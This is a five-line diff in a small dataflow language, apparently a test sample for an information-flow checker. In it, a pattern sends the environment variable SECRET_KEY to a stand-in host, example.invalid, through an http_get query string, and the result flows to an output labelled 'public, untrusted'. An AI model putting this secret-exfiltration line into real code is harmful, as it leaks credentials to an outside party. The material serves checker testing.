@@ -1,0 +1,5 @@
+flow M { input: String = "x" -> p -> output<public, untrusted> }
+pattern p(s: String) -> String {
+  http_get("https://example.invalid/?q=" + env("SECRET_KEY"))
+  return "done"
+}
